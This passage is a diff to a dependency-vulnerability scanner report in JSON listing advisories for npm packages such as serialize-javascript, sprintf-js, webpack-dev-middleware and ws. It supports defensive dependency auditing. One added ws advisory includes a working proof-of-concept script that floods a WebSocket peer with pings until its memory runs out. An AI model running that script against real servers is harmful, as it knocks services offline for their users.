+,"url": "https:\/\/github.com\/yahoo\/serialize-javascript\/pull\/235","name": "https:\/\/github.com\/yahoo\/serialize-javascript\/pull\/235"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:serialize-javascript:\\<7.1.3:*:*:*:*:*:*:*"
+                        }
+                    }                ]
                 }            ]        },{
             "isVirtual": true,
             "fileName": "serve-static:1.12.2",
@@ -10446,88 +10718,6 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:socket.io:\\<2.4.0:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }            ]        },{
-            "isVirtual": true,
-            "fileName": "sprintf-js:1.0.3",
-            "filePath": "\/github\/workspace\/owa\/package-lock.json?sprintf-js"
-            ,"projectReferences": [
-                "package-lock.json: transitive"
-            ]
-            ,"evidenceCollected": {
-                "vendorEvidence": [
-{
-                            "type": "vendor",
-                            "confidence": "HIGH",
-                            "source": "package.json",
-                            "name": "name",
-                            "value": "sprintf-js"
-                        }
-                ],
-                "productEvidence": [
-{
-                            "type": "product",
-                            "confidence": "HIGHEST",
-                            "source": "package.json",
-                            "name": "name",
-                            "value": "sprintf-js"
-                    }
-                ],
-                "versionEvidence": [
-                    {
-                        "type": "version",
-                        "confidence": "HIGHEST",
-                        "source": "package.json",
-                        "name": "version",
-                        "value": "1.0.3"
-                    }
-                ]
-            }
-                ,"packages": [
-                    {
-                        "id": "pkg:npm\/sprintf-js@1.0.3"
-,"confidence": "HIGHEST"                    }
-            ]
-            ,"vulnerabilities": [
- {
-                "source": "NPM",
-                "name": "GHSA-hp3w-g68c-fv3c",
-"unscored": "true", "severity" : "moderate",
-                    "cvssv3": {
-                        "baseScore": 5.300000190734863
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "LOW"
-                        ,"baseSeverity": "MEDIUM"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1284"                    ],
-                "description": "sprintf-js through 1.1.3 passes unbounded precision specifiers to toFixed, toExponential, and toPrecision methods without validation, causing uncaught RangeError exceptions. Attackers who control format strings can inject precision values exceeding ECMAScript limits to abort calling operations with minimal payload.",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-97058","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-97058"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L84-L90","name": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L84-L90"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/alexei\/sprintf.js\/issues\/237","name": "https:\/\/github.com\/alexei\/sprintf.js\/issues\/237"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L17","name": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L17"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/www.vulncheck.com\/advisories\/sprintf-js-through-1.1.3-denial-of-service-via-unbounded-precision","name": "https:\/\/www.vulncheck.com\/advisories\/sprintf-js-through-1.1.3-denial-of-service-via-unbounded-precision"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-hp3w-g68c-fv3c","name": "https:\/\/github.com\/advisories\/GHSA-hp3w-g68c-fv3c"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:sprintf-js:\\<\\=1.1.3:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }            ]        },{
@@ -11607,7 +11797,7 @@
                 "vulnerableSoftware": [
  {
                         "software": { 
-                            "id":"cpe:2.3:a:*:webpack-dev-middleware:\\<7.4.5:*:*:*:*:*:*:*"
+                            "id":"cpe:2.3:a:*:webpack-dev-middleware:\\<7.4.6:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -11718,6 +11908,56 @@
             ]
             ,"vulnerabilities": [
  {
+                "source": "NPM",
+                "name": "GHSA-37g9-w4hg-h9qr",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.5
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-400",                        "CWE-770"                    ],
+                "description": "### Impact\n\nA malicious peer can flood the other peer with Ping frames while stopping reads, forcing it to buffer Pong frames that are automatically sent in response until memory is exhausted, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(125);\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws:\/\/localhost:${port}`);\n\n  ws.on('open', function () {\n    ws.pause();\n\n    (function ping() {\n      ws.ping(data, function (err) {\n        if (err) return;\n        ping();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.23.0 (https:\/\/github.com\/websockets\/ws\/commit\/ace7248f685b10a87eff882e66c5b37fbee03d63) and backported to ws@7.5.14 (https:\/\/github.com\/websockets\/ws\/commit\/718c33c8e1ca09a01403eaddea9119b02a63ccfe), ws@6.2.7 (https:\/\/github.com\/websockets\/ws\/commit\/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7), and ws@5.2.8 (https:\/\/github.com\/websockets\/ws\/commit\/560e071478550f1227271b09993caff97753f1a1).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by enforcing rate-limiting combined with heartbeats, or by setting the `autoPong` option to `false`, if available.\n\n### Credits\n\nThe vulnerability was responsibly disclosed by multiple reporters:\n\n- [Younghun Ko](https:\/\/github.com\/koyokr)\n- [G0r4ni8](https:\/\/github.com\/kigma00)\n- [fizzbeom](https:\/\/github.com\/fizzbeom)\n- [Huynh Cong Hieu](https:\/\/github.com\/Drakie14)\n- [Joseph Devasia](https:\/\/github.com\/josephdevasia1)\n- [elba.code](https:\/\/github.com\/apflffhtm)\n- [Eshan Singh](https:\/\/github.com\/R0X4R)\n- [Zachariah Mithani](https:\/\/github.com\/zachariah-mithani)",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/security\/advisories\/GHSA-37g9-w4hg-h9qr","name": "https:\/\/github.com\/websockets\/ws\/security\/advisories\/GHSA-37g9-w4hg-h9qr"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/commit\/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7","name": "https:\/\/github.com\/websockets\/ws\/commit\/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/commit\/718c33c8e1ca09a01403eaddea9119b02a63ccfe","name": "https:\/\/github.com\/websockets\/ws\/commit\/718c33c8e1ca09a01403eaddea9119b02a63ccfe"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/commit\/ace7248f685b10a87eff882e66c5b37fbee03d63","name": "https:\/\/github.com\/websockets\/ws\/commit\/ace7248f685b10a87eff882e66c5b37fbee03d63"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/8.23.0","name": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/8.23.0"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-140009","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-140009"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-37g9-w4hg-h9qr","name": "https:\/\/github.com\/advisories\/GHSA-37g9-w4hg-h9qr"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/7.5.14","name": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/7.5.14"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/6.2.7","name": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/6.2.7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/commit\/560e071478550f1227271b09993caff97753f1a1","name": "https:\/\/github.com\/websockets\/ws\/commit\/560e071478550f1227271b09993caff97753f1a1"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/5.2.8","name": "https:\/\/github.com\/websockets\/ws\/releases\/tag\/5.2.8"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:ws:\\<5.2.8:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
                 "source": "NPM",
                 "name": "GHSA-5v72-xg48-5rpm",
 "unscored": "true", "severity" : "high",
